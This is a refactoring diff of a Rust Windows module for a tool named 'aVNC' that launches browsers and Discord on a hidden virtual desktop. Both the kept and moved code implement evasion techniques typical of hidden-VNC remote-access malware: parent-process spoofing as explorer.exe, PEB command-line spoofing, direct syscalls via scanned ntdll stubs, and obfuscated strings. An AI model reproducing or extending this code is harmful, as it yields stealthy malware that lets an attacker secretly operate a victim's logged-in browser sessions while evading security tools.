@@ -1,9 +1,15 @@
+pub mod paths;
+pub mod syscalls;
+pub mod desktop;
+pub mod window;
+
+pub use desktop::VirtualDesktop;
+pub use window::find_avnc_window;
+
 use anyhow::Result;
-// Removed unused imports
 
 #[cfg(windows)]
 use windows::Win32::Foundation::{HANDLE, CloseHandle};
-#[cfg(windows)]
 
 #[cfg(windows)]
 pub struct JobGuard {
@@ -27,322 +33,9 @@ impl Drop for JobGuard {
 }
 
 #[cfg(windows)]
-pub fn expand_env_vars(path: &str) -> String {
-    let mut result = String::new();
-    let mut chars = path.chars().peekable();
-    while let Some(c) = chars.next() {
-        if c == '%' {
-            let mut var_name = String::new();
-            let mut found_closing = false;
-            while let Some(&next_c) = chars.peek() {
-                if next_c == '%' {
-                    chars.next();
-                    found_closing = true;
-                    break;
-                } else if next_c == '\\' || next_c == '/' {
-                    break;
-                } else {
-                    var_name.push(chars.next().unwrap_or('?'));
-                }
-            }
-            if found_closing && !var_name.is_empty() {
-                if let Ok(val) = std::env::var(&var_name) {
-                    result.push_str(&val);
-                } else {
-                    result.push('%');
-                    result.push_str(&var_name);
-                    result.push('%');
-                }
-            } else {
-                result.push('%');
-                result.push_str(&var_name);
-            }
-        } else {
-            result.push(c);
-        }
-    }
-    result
-}
-
-#[cfg(windows)]
-pub fn parse_command_line(cmdline: &str) -> (String, Vec<String>) {
-    let cmdline = cmdline.trim();
-    if cmdline.is_empty() {
-        return (String::new(), Vec::new());
-    }
-
-    use windows::Win32::UI::Shell::CommandLineToArgvW;
-    use windows::Win32::Foundation::LocalFree;
-    use windows::core::PCWSTR;
-    use std::os::windows::ffi::OsStringExt;
-    use std::ffi::OsString;
-
-    let mut argc = 0;
-    let mut args = Vec::new();
-    let program;
-
-    let mut cmdline_utf16: Vec<u16> = cmdline.encode_utf16().collect();
-    cmdline_utf16.push(0);
-
-    unsafe {
-        let argv = CommandLineToArgvW(PCWSTR(cmdline_utf16.as_ptr()), &mut argc);
-        if !argv.is_null() && argc > 0 {
-            let argv_slice = std::slice::from_raw_parts(argv, argc as usize);
-            let mut raw_args = Vec::new();
-            for i in 0..argc {
-                let arg_ptr = argv_slice[i as usize];
-                if !arg_ptr.is_null() {
-                    let mut len = 0;
-                    while *arg_ptr.0.add(len) != 0 { len += 1; }
-                    let slice = std::slice::from_raw_parts(arg_ptr.0, len);
-                    let arg_str = OsString::from_wide(slice).to_string_lossy().into_owned();
-                    raw_args.push(arg_str);
-                }
-            }
-            let _ = LocalFree(windows::Win32::Foundation::HLOCAL(argv as _));
-
-            if raw_args.is_empty() {
-                program = cmdline.to_string();
-            } else {
-                let mut path_candidate = raw_args[0].clone();
-                let mut found_idx = 0;
-                
-                if !cmdline.starts_with('"') && !std::path::Path::new(&path_candidate).exists() {
-                    let mut current_build = raw_args[0].clone();
-                    for i in 1..raw_args.len() {
-                        current_build = format!("{} {}", current_build, raw_args[i]);
-                        if std::path::Path::new(&current_build).exists() {
-                            path_candidate = current_build.clone();
-                            found_idx = i;
-                            break;
-                        }
-                    }
-                }
-                
-                program = path_candidate;
-                for i in (found_idx + 1)..raw_args.len() {
-                    args.push(raw_args[i].clone());
-                }
-            }
-        } else {
-            program = cmdline.to_string();
-        }
-    }
-    (program, args)
-}
-
-pub fn find_latest_discord_exe() -> Option<String> {
-    let local_appdata = std::env::var(obf_macro::obf!("LOCALAPPDATA").as_str()).ok()?;
-    let discord_dir = std::path::Path::new(&local_appdata).join(obf_macro::obf!("Discord").as_str());
-    if !discord_dir.exists() {
-        return None;
-    }
-
-    let mut latest_ver: Option<Vec<u32>> = None;
-    let mut latest_path = None;
-
-    if let Ok(entries) = std::fs::read_dir(discord_dir) {
-        for entry in entries.flatten() {
-            let path = entry.path();
-            if path.is_dir()
-                && let Some(name) = path.file_name().and_then(|n| n.to_str())
-                    && let Some(ver_str) = name.strip_prefix("app-") {
-                        let ver_parts: Vec<u32> = ver_str
-                            .split('.')
-                            .map(|s| s.parse::<u32>().unwrap_or(0))
-                            .collect();
-                        if latest_ver.as_ref().map_or(true, |lv| ver_parts > *lv) {
-                            let exe_path = path.join(obf_macro::obf!("Discord.exe").as_str());
-                            if exe_path.exists() {
-                                latest_ver = Some(ver_parts);
-                                latest_path = Some(exe_path.to_string_lossy().to_string());
-                            }
-                        }
-                    }
-        }
-    }
-    latest_path
-}
-
-#[cfg(windows)]
-pub fn find_browser_in_registry(exe_name: &str) -> Option<String> {
-    use winreg::{RegKey, enums::{HKEY_LOCAL_MACHINE, HKEY_CURRENT_USER, KEY_READ}};
-    
-    let path = format!(r"SOFTWARE\Microsoft\Windows\CurrentVersion\App Paths\{}", exe_name);
-    
-    // 1. Try HKEY_CURRENT_USER first (user-local installation)
-    if let Ok(hkcu) = RegKey::predef(HKEY_CURRENT_USER).open_subkey_with_flags(&path, KEY_READ)
-        && let Ok(val) = hkcu.get_value::<String, _>("") {
-            let cleaned = val.trim_matches('"').to_string();
-            if std::path::Path::new(&cleaned).exists() {
-                return Some(cleaned);
-            }
-        }
-    
-    // 2. Try HKEY_LOCAL_MACHINE next (system-wide installation)
-    if let Ok(hklm) = RegKey::predef(HKEY_LOCAL_MACHINE).open_subkey_with_flags(&path, KEY_READ)
-        && let Ok(val) = hklm.get_value::<String, _>("") {
-            let cleaned = val.trim_matches('"').to_string();
-            if std::path::Path::new(&cleaned).exists() {
-                return Some(cleaned);
-            }
-        }
-    
-    None
-}
-
-#[cfg(windows)]
-pub fn resolve_browser_path(program: &str) -> String {
-    let prog_lower = program.to_lowercase();
-    
-    // If the path already exists directly, return it
-    if std::path::Path::new(program).exists() {
-        return program.to_string();
-    }
-    
-    let prog_clean = program.trim_matches('"');
-    if std::path::Path::new(prog_clean).exists() {
-        return prog_clean.to_string();
-    }
-    
-    let (exe_name, common_paths) = if prog_lower.contains("chrome") {
-        let local_appdata = std::env::var(obf_macro::obf!("LOCALAPPDATA").as_str()).unwrap_or_default();
-        let program_files = std::env::var(obf_macro::obf!("ProgramFiles").as_str()).unwrap_or_else(|_| obf_macro::obf!("C:\\Program Files").as_str().to_string());
-        let program_files_x86 = std::env::var(obf_macro::obf!("ProgramFiles(x86)").as_str()).unwrap_or_else(|_| obf_macro::obf!("C:\\Program Files (x86)").as_str().to_string());
-        (
-            obf_macro::obf!("chrome.exe").as_str().to_string(),
-            vec![
-                format!(r"{}\Google\Chrome\Application\chrome.exe", program_files),
-                format!(r"{}\Google\Chrome\Application\chrome.exe", program_files_x86),
-                format!(r"{}\Google\Chrome\Application\chrome.exe", local_appdata),
-            ]
-        )
-    } else if prog_lower.contains("msedge") || prog_lower.contains("edge") {
-        let program_files = std::env::var(obf_macro::obf!("ProgramFiles").as_str()).unwrap_or_else(|_| obf_macro::obf!("C:\\Program Files").as_str().to_string());
-        let program_files_x86 = std::env::var(obf_macro::obf!("ProgramFiles(x86)").as_str()).unwrap_or_else(|_| obf_macro::obf!("C:\\Program Files (x86)").as_str().to_string());
-        (
-            obf_macro::obf!("msedge.exe").as_str().to_string(),
-            vec![
-                format!(r"{}\Microsoft\Edge\Application\msedge.exe", program_files_x86),
-                format!(r"{}\Microsoft\Edge\Application\msedge.exe", program_files),
-            ]
-        )
-    } else if prog_lower.contains("brave") {
-        let local_appdata = std::env::var(obf_macro::obf!("LOCALAPPDATA").as_str()).unwrap_or_default();
-        let program_files = std::env::var(obf_macro::obf!("ProgramFiles").as_str()).unwrap_or_else(|_| obf_macro::obf!("C:\\Program Files").as_str().to_string());
-        (
-            obf_macro::obf!("brave.exe").as_str().to_string(),
-            vec![
-                format!(r"{}\BraveSoftware\Brave-Browser\Application\brave.exe", program_files),
-                format!(r"{}\BraveSoftware\Brave-Browser\Application\brave.exe", local_appdata),
-            ]
-        )
-    } else if prog_lower.contains("firefox") {
-        let program_files = std::env::var(obf_macro::obf!("ProgramFiles").as_str()).unwrap_or_else(|_| obf_macro::obf!("C:\\Program Files").as_str().to_string());
-        let program_files_x86 = std::env::var(obf_macro::obf!("ProgramFiles(x86)").as_str()).unwrap_or_else(|_| obf_macro::obf!("C:\\Program Files (x86)").as_str().to_string());
-        (
-            obf_macro::obf!("firefox.exe").as_str().to_string(),
-            vec![
-                format!(r"{}\Mozilla Firefox\firefox.exe", program_files),
-                format!(r"{}\Mozilla Firefox\firefox.exe", program_files_x86),
-            ]
-        )
-    } else {
-        return program.to_string();
-    };
-    
-    // 1. Try registry lookup
-    if let Some(reg_path) = find_browser_in_registry(&exe_name) {
-        tracing::info!("aVNC Registry Lookup: Resolved '{}' via App Paths to '{}'", program, reg_path);
-        return reg_path;
-    }
-    
-    // 2. Try common installation paths
-    for path in common_paths {
-        if std::path::Path::new(&path).exists() {
-            tracing::info!("aVNC Registry Lookup: Resolved '{}' via well-known path to '{}'", program, path);
-            return path;
-        }
-    }
-    
-    program.to_string()
-}
-
-pub fn cleanup_old_profiles() {
-    if let Ok(local_appdata) = std::env::var(obf_macro::obf!("LOCALAPPDATA").as_str()) {
-        let temp_path = std::path::PathBuf::from(local_appdata).join(obf_macro::obf!("Temp").as_str());
-        if let Ok(entries) = std::fs::read_dir(temp_path) {
-            for entry in entries.flatten() {
-                let p = entry.path();
-                if p.is_dir()
-                    && let Some(name) = p.file_name().and_then(|n| n.to_str())
-                        && name.starts_with("~DF") && name.ends_with(".tmp") {
-                            let _ = std::fs::remove_dir_all(&p);
-                        }
-            }
-        }
-    }
-}
-
-#[cfg(windows)]
-
-#[cfg(windows)]
-use windows::Win32::System::StationsAndDesktops::{HDESK, CreateDesktopW, CloseDesktop, SetThreadDesktop, GetThreadDesktop, DESKTOP_CONTROL_FLAGS};
-#[cfg(windows)]
-use windows::core::{PCWSTR, HSTRING, PWSTR};
-
-#[cfg(windows)]
-pub struct VirtualDesktop {
-    pub hdesk: HDESK,
-    pub name: String,
-    pub original_hdesk: HDESK,
-}
-
-#[cfg(windows)]
-impl VirtualDesktop {
-    pub fn create(name: &str) -> Result<Self> {
-        unsafe {
-            use windows::Win32::System::Threading::GetCurrentThreadId;
-            let original_hdesk = GetThreadDesktop(GetCurrentThreadId())
-                .map_err(|e| anyhow::anyhow!("GetThreadDesktop failed: {}", e))?;
-            
-            let hstring = HSTRING::from(name);
-            let hdesk = CreateDesktopW(
-                &hstring,
-                PCWSTR::null(),
-                None,
-                DESKTOP_CONTROL_FLAGS(0),
-                0x01FF | 0x000F0000, // DESKTOP_ALL_ACCESS
-                None,
-            ).map_err(|e| anyhow::anyhow!("CreateDesktopW failed: {}", e))?;
-            
-            Ok(Self { hdesk, name: name.to_string(), original_hdesk })
-        }
-    }
-
-    pub fn switch_thread(&self) -> Result<()> {
-        unsafe {
-            SetThreadDesktop(self.hdesk).map_err(|e| anyhow::anyhow!("SetThreadDesktop failed: {}", e))?;
-            Ok(())
-        }
-    }
-}
-
-#[cfg(windows)]
-impl Drop for VirtualDesktop {
-    fn drop(&mut self) {
-        unsafe {
-            let _ = SetThreadDesktop(self.original_hdesk);
-            let _ = CloseDesktop(self.hdesk);
-        }
-    }
-}
-
 fn create_env_block(appdata: &str, local_appdata: &str) -> Vec<u16> {
     use std::collections::BTreeMap;
     
-    // BTreeMap keeps keys sorted. We use uppercased keys for sorting, 
-    // but we need to store the original casing for the environment string.
     let mut vars: BTreeMap<String, String> = std::env::vars()
         .map(|(k, v)| (k.to_uppercase(), format!("{}={}", k, v)))
         .collect();
@@ -359,135 +52,25 @@ fn create_env_block(appdata: &str, local_appdata: &str) -> Vec<u16> {
     block
 }
 
-#[cfg(all(windows, target_arch = "x86_64"))]
-pub mod syscalls {
-    use std::ffi::c_void;
-
-    pub unsafe fn get_ssn_by_name(name: &str) -> u32 { unsafe {
-        use windows::Win32::System::LibraryLoader::{GetModuleHandleW, GetProcAddress};
-        use windows::Win32::System::Memory::IsBadReadPtr;
-        use windows::core::{PCWSTR, PCSTR};
-        let ntdll_name: Vec<u16> = obf_macro::obf!("ntdll.dll").as_str().encode_utf16().chain(std::iter::once(0)).collect();
-        let h_ntdll = GetModuleHandleW(PCWSTR(ntdll_name.as_ptr())).unwrap_or_default();
-        if h_ntdll.is_invalid() { return 0; }
-        let c_name = std::ffi::CString::new(name).unwrap_or_default();
-        let addr = GetProcAddress(h_ntdll, PCSTR(c_name.as_ptr() as *const u8));
-        if let Some(func) = addr {
-            let ptr = func as *const u8;
-            if IsBadReadPtr(Some(ptr as _), 8).0 == 0
-                && *ptr == 0x4C && *ptr.add(1) == 0x8B && *ptr.add(2) == 0xD1 && *ptr.add(3) == 0xB8 {
-                    return *(ptr.add(4) as *const u32);
-                }
-            for i in 1..=500 {
-                let down = ptr.add(i * 32);
-                if IsBadReadPtr(Some(down as _), 8).0 == 0
-                    && *down == 0x4C && *down.add(1) == 0x8B && *down.add(2) == 0xD1 && *down.add(3) == 0xB8 {
-                        return (*(down.add(4) as *const u32)) - i as u32;
-                    }
-                let up = ptr.sub(i * 32);
-                if IsBadReadPtr(Some(up as _), 8).0 == 0
-                    && *up == 0x4C && *up.add(1) == 0x8B && *up.add(2) == 0xD1 && *up.add(3) == 0xB8 {
-                        return (*(up.add(4) as *const u32)) + i as u32;
-                    }
-            }
-        }
-        0
-    }}
-
-    pub unsafe fn create_syscall_stub(ssn: u32) -> *mut c_void { unsafe {
-        use windows::Win32::System::Memory::{VirtualAlloc, VirtualProtect, MEM_COMMIT, MEM_RESERVE, PAGE_EXECUTE_READWRITE, PAGE_EXECUTE_READ};
-        let stub_len = 11;
-        let mem = VirtualAlloc(None, stub_len, MEM_COMMIT | MEM_RESERVE, PAGE_EXECUTE_READWRITE);
-        if mem.is_null() { return std::ptr::null_mut(); }
-        
-        let mem_slice = std::slice::from_raw_parts_mut(mem as *mut u8, stub_len);
-        mem_slice[0] = 0x4C; mem_slice[1] = 0x8B; mem_slice[2] = 0xD1;
-        mem_slice[3] = 0xB8;
-        let ssn_bytes = ssn.to_le_bytes();
-        mem_slice[4..8].copy_from_slice(&ssn_bytes);
-        mem_slice[8] = 0x0F; mem_slice[9] = 0x05;
-        mem_slice[10] = 0xC3;
-        
-        let mut old_protect = windows::Win32::System::Memory::PAGE_PROTECTION_FLAGS(0);
-        let _ = VirtualProtect(mem, stub_len, PAGE_EXECUTE_READ, &mut old_protect);
-        mem
-    }}
-}
-
-#[cfg(all(windows, target_arch = "x86_64"))]
-#[repr(C)]
-pub struct UNICODE_STRING {
-    pub length: u16,
-    pub maximum_length: u16,
-    pub _padding: u32,
-    pub buffer: *mut u16,
-}
-
-#[cfg(all(windows, target_arch = "x86_64"))]
-#[repr(C)]
-pub struct RTL_USER_PROCESS_PARAMETERS {
-    pub maximum_length: u32,
-    pub length: u32,
-    pub flags: u32,
-    pub debug_flags: u32,
-    pub console_handle: usize,
-    pub console_flags: u32,
-    pub _padding: u32,
-    pub standard_input: usize,
-    pub standard_output: usize,
-    pub standard_error: usize,
-    pub current_directory: [u8; 24],
-    pub dll_path: UNICODE_STRING,
-    pub image_path_name: UNICODE_STRING,
-    pub command_line: UNICODE_STRING,
-}
-
-#[cfg(all(windows, target_arch = "x86_64"))]
-#[repr(C)]
-pub struct PEB {
-    pub inherited_address_space: u8,
-    pub read_image_file_exec_options: u8,
-    pub being_debugged: u8,
-    pub bit_field: u8,
-    pub _padding: u32,
-    pub mutant: usize,
-    pub image_base_address: *mut std::ffi::c_void,
-    pub ldr: *mut std::ffi::c_void,
-    pub process_parameters: *mut RTL_USER_PROCESS_PARAMETERS,
-}
-
-#[cfg(all(windows, target_arch = "x86_64"))]
-#[repr(C)]
-pub struct PROCESS_BASIC_INFORMATION {
-    pub exit_status: i32,
-    pub _padding1: u32,
-    pub peb_base_address: *mut PEB,
-    pub affinity_mask: usize,
-    pub base_priority: i32,
-    pub _padding2: u32,
-    pub unique_process_id: usize,
-    pub inherited_from_unique_process_id: usize,
-}
-
 #[cfg(windows)]
 pub fn spawn_isolated_app(
     raw_path: &str,
     job_guard: &mut JobGuard,
     desktop_name: Option<&str>,
 ) -> Result<(u32, std::path::PathBuf)> {
-    cleanup_old_profiles();
+    paths::cleanup_old_profiles();
 
-    let expanded_cmdline = expand_env_vars(raw_path);
-    let (mut program, mut args) = parse_command_line(&expanded_cmdline);
+    let expanded_cmdline = paths::expand_env_vars(raw_path);
+    let (mut program, mut args) = paths::parse_command_line(&expanded_cmdline);
 
     if program.to_lowercase().contains("discord\\update.exe")
-        && let Some(real_discord) = find_latest_discord_exe() {
+        && let Some(real_discord) = paths::find_latest_discord_exe() {
             tracing::info!("aVNC: Intercepted Discord launcher, resolved to direct exe: '{}'", real_discord);
             program = real_discord;
             args = Vec::new();
         }
 
-    let resolved_program = resolve_browser_path(&program);
+    let resolved_program = paths::resolve_browser_path(&program);
     tracing::info!("aVNC: Spawning isolated program: '{}' (resolved from '{}') with args {:?}", resolved_program, program, args);
 
     let local_appdata = std::env::var(obf_macro::obf!("LOCALAPPDATA").as_str())
@@ -572,7 +155,8 @@ pub fn spawn_isolated_app(
     use windows::Win32::System::Threading::{CreateProcessW, PROCESS_INFORMATION, NORMAL_PRIORITY_CLASS, STARTF_USESHOWWINDOW, CREATE_UNICODE_ENVIRONMENT, InitializeProcThreadAttributeList, UpdateProcThreadAttribute, DeleteProcThreadAttributeList, CREATE_SUSPENDED};
     use windows::Win32::UI::WindowsAndMessaging::SW_SHOWMAXIMIZED;
     use windows::Win32::System::Threading::{PROC_THREAD_ATTRIBUTE_PARENT_PROCESS, STARTUPINFOEXW};
-    use windows::Win32::Foundation::{HANDLE, CloseHandle, BOOL};
+    use windows::Win32::Foundation::BOOL;
+    use windows::core::{PWSTR, PCWSTR};
 
     // 1. Find explorer.exe to spoof as parent
     let mut parent_handle: Option<HANDLE> = None;
@@ -668,20 +252,19 @@ pub fn spawn_isolated_app(
     create_res.map_err(|e| anyhow::anyhow!("CreateProcessW failed: {}", e))?;
     
     unsafe {
-
         // PEB Spoofing for Command Line
         use windows::Win32::System::Diagnostics::Debug::{ReadProcessMemory, WriteProcessMemory};
         use windows::Win32::System::Memory::{VirtualAllocEx, MEM_COMMIT, MEM_RESERVE, PAGE_READWRITE};
         
-        let ssn = syscalls::get_ssn_by_name(obf_macro::obf!("NtQueryInformationProcess").as_str());
+        let ssn = syscalls::syscalls::get_ssn_by_name(obf_macro::obf!("NtQueryInformationProcess").as_str());
         if ssn != 0 {
-            let stub = syscalls::create_syscall_stub(ssn);
+            let stub = syscalls::syscalls::create_syscall_stub(ssn);
             if !stub.is_null() {
                 let nt_query_information_process: unsafe extern "system" fn(
                     HANDLE, u32, *mut std::ffi::c_void, u32, *mut u32
                 ) -> i32 = std::mem::transmute(stub);
 
-                let mut pbi = PROCESS_BASIC_INFORMATION {
+                let mut pbi = syscalls::PROCESS_BASIC_INFORMATION {
                     exit_status: 0,
                     _padding1: 0,
                     peb_base_address: std::ptr::null_mut(),
@@ -697,18 +280,18 @@ pub fn spawn_isolated_app(
                     pi.hProcess,
                     0, // ProcessBasicInformation
                     &mut pbi as *mut _ as *mut std::ffi::c_void,
-                    std::mem::size_of::<PROCESS_BASIC_INFORMATION>() as u32,
+                    std::mem::size_of::<syscalls::PROCESS_BASIC_INFORMATION>() as u32,
                     &mut ret_len,
                 );
 
                 if status >= 0 && !pbi.peb_base_address.is_null() {
-                    let mut peb = std::mem::MaybeUninit::<PEB>::uninit();
+                    let mut peb = std::mem::MaybeUninit::<syscalls::PEB>::uninit();
                     let mut bytes_read = 0;
-                    if ReadProcessMemory(pi.hProcess, pbi.peb_base_address as *const _, peb.as_mut_ptr() as *mut _, std::mem::size_of::<PEB>(), Some(&mut bytes_read)).is_ok() {
+                    if ReadProcessMemory(pi.hProcess, pbi.peb_base_address as *const _, peb.as_mut_ptr() as *mut _, std::mem::size_of::<syscalls::PEB>(), Some(&mut bytes_read)).is_ok() {
                         let peb = peb.assume_init();
                         if !peb.process_parameters.is_null() {
-                            let mut params = std::mem::MaybeUninit::<RTL_USER_PROCESS_PARAMETERS>::uninit();
-                            if ReadProcessMemory(pi.hProcess, peb.process_parameters as *const _, params.as_mut_ptr() as *mut _, std::mem::size_of::<RTL_USER_PROCESS_PARAMETERS>(), Some(&mut bytes_read)).is_ok() {
+                            let mut params = std::mem::MaybeUninit::<syscalls::RTL_USER_PROCESS_PARAMETERS>::uninit();
+                            if ReadProcessMemory(pi.hProcess, peb.process_parameters as *const _, params.as_mut_ptr() as *mut _, std::mem::size_of::<syscalls::RTL_USER_PROCESS_PARAMETERS>(), Some(&mut bytes_read)).is_ok() {
                                 let mut params = params.assume_init();
                                 
                                 let real_byte_len = ((cmdline_utf16.len() - 1) * 2) as u16;
@@ -737,7 +320,7 @@ pub fn spawn_isolated_app(
                                         pi.hProcess,
                                         p_cmdline as *mut _,
                                         &params.command_line as *const _ as *const _,
-                                        std::mem::size_of::<UNICODE_STRING>(),
+                                        std::mem::size_of::<syscalls::UNICODE_STRING>(),
                                         Some(&mut bytes_written)
                                     );
                                     tracing::info!("aVNC: PEB spoofed command line successfully with SOTA memory allocation (Direct Syscall)");
@@ -761,159 +344,10 @@ pub fn spawn_isolated_app(
     Ok((pi.dwProcessId, avnc_profile_dir))
 }
 
-
-
-#[cfg(windows)]
-pub fn build_descendant_set(target_pid: u32) -> std::collections::HashSet<u32> {
-    use std::collections::{HashSet, HashMap, VecDeque};
-    use std::ffi::c_void;
-    
-    let mut valid_pids = HashSet::new();
-    valid_pids.insert(target_pid);
-    
-    // Define types directly to avoid winapi/ntapi private export issues
-    type NTSTATUS = i32;
-    type SYSTEM_INFORMATION_CLASS = u32;
-    const STATUS_INFO_LENGTH_MISMATCH: NTSTATUS = 0xC0000004_u32 as i32;
-
-    const SYSTEM_PROCESS_INFORMATION: SYSTEM_INFORMATION_CLASS = 5;
-    
-    #[repr(C)]
-    struct SYSTEM_PROCESS_INFORMATION_STRUCT {
-        next_entry_offset: u32,
-        number_of_threads: u32,
-        working_set_private_size: i64,
-        hard_fault_count: u32,
-        number_of_threads_high_watermark: u32,
-        cycle_time: u64,
-        create_time: i64,
-        user_time: i64,
-        kernel_time: i64,
-        image_name_length: u16,
-        image_name_maximum_length: u16,
-        image_name_buffer: *mut u16,
-        base_priority: i32,
-        unique_process_id: usize,
-        inherited_from_unique_process_id: usize,
-        handle_count: u32,
-        session_id: u32,
-        unique_process_key: usize,
-    }
-
-    unsafe {
-        let ssn = syscalls::get_ssn_by_name(obf_macro::obf!("NtQuerySystemInformation").as_str());
-        if ssn != 0 {
-            let stub = syscalls::create_syscall_stub(ssn);
-            if !stub.is_null() {
-                let nt_query_system_information: extern "system" fn(
-                    SYSTEM_INFORMATION_CLASS,
-                    *mut c_void,
-                    u32,
-                    *mut u32,
-                ) -> NTSTATUS = std::mem::transmute(stub);
-
-            let mut buffer_size: u32 = 0;
-            let mut status = nt_query_system_information(SYSTEM_PROCESS_INFORMATION, std::ptr::null_mut(), 0, &mut buffer_size);
-            
-            if status == STATUS_INFO_LENGTH_MISMATCH {
-                let mut buffer: Vec<u8> = vec![0; buffer_size as usize];
-                status = nt_query_system_information(SYSTEM_PROCESS_INFORMATION, buffer.as_mut_ptr() as *mut c_void, buffer_size, &mut buffer_size);
-                
-                if status >= 0 { // NT_SUCCESS
-                    let mut tree: HashMap<u32, Vec<u32>> = HashMap::new();
-                    let mut offset = 0;
-                    
-                    loop {
-                        let process_info = &*(buffer.as_ptr().add(offset) as *const SYSTEM_PROCESS_INFORMATION_STRUCT);
-                        let pid = process_info.unique_process_id as u32;
-                        let ppid = process_info.inherited_from_unique_process_id as u32;
-                        
-                        tree.entry(ppid).or_default().push(pid);
-                        
-                        if process_info.next_entry_offset == 0 {
-                            break;
-                        }
-                        offset += process_info.next_entry_offset as usize;
-                    }
-                    
-                    // BFS to find all descendants in O(N)
-                    let mut queue = VecDeque::new();
-                    queue.push_back(target_pid);
-                    
-                    while let Some(current_pid) = queue.pop_front() {
-                        if let Some(children) = tree.get(&current_pid) {
-                            for &child_pid in children {
-                                if valid_pids.insert(child_pid) {
-                                    queue.push_back(child_pid);
-                                }
-                            }
-                        }
-                    }
-                }
-            }
-                let _ = windows::Win32::System::Memory::VirtualFree(stub, 0, windows::Win32::System::Memory::MEM_RELEASE);
-            }
-        }
-    }
-    valid_pids
-}
-
-#[cfg(windows)]
-struct EnumState {
-    valid_pids: std::collections::HashSet<u32>,
-    found_hwnd: Option<windows::Win32::Foundation::HWND>,
-}
-
-#[cfg(windows)]
-pub fn find_avnc_window(target_pid: Option<u32>) -> Option<windows::Win32::Foundation::HWND> {
-    use windows::Win32::Foundation::{HWND, LPARAM, BOOL, TRUE};
-    use windows::Win32::UI::WindowsAndMessaging::{EnumWindows, IsWindowVisible, GetWindowTextLengthW, GetWindowThreadProcessId};
-
-    let valid_pids = if let Some(pid) = target_pid {
-        build_descendant_set(pid)
-    } else {
-        std::collections::HashSet::new()
-    };
-
-    let mut state = EnumState {
-        valid_pids,
-        found_hwnd: None,
-    };
-
-    unsafe extern "system" fn enum_func(hwnd: HWND, lparam: LPARAM) -> BOOL {
-        let state = unsafe { &mut *(lparam.0 as *mut EnumState) };
-        unsafe {
-            if IsWindowVisible(hwnd).as_bool() && GetWindowTextLengthW(hwnd) > 0 {
-                let mut rect = windows::Win32::Foundation::RECT::default();
-                let _ = windows::Win32::UI::WindowsAndMessaging::GetWindowRect(hwnd, &mut rect);
-                if (rect.right - rect.left) > 100 && (rect.bottom - rect.top) > 100 {
-                    if !state.valid_pids.is_empty() {
-                        let mut pid = 0;
-                        let _ = GetWindowThreadProcessId(hwnd, Some(&mut pid));
-                        if !state.valid_pids.contains(&pid) {
-                            return TRUE; // Continue enumerating
-                        }
-                    }
-                    
-                    state.found_hwnd = Some(hwnd);
-                    return BOOL(0); // Stop enumerating
-                }
-            }
-        }
-        TRUE
-    }
-
-    unsafe {
-        let _ = EnumWindows(Some(enum_func), LPARAM(&mut state as *mut _ as isize));
-    }
-    
-    state.found_hwnd
-}
-
 #[cfg(windows)]
 #[cfg(test)]
 mod tests {
-    use super::*;
+    use super::paths::parse_command_line;
 
     #[test]
     fn test_parse_command_line() {
@@ -929,6 +363,4 @@ mod tests {
         assert_eq!(prog, r#"C:\MySpace\app.exe"#);
         assert_eq!(args, vec![r#"--my-arg=some spaced arg"#.to_string()]);
     }
-
-    // Removed unused test_windows_imports
 }
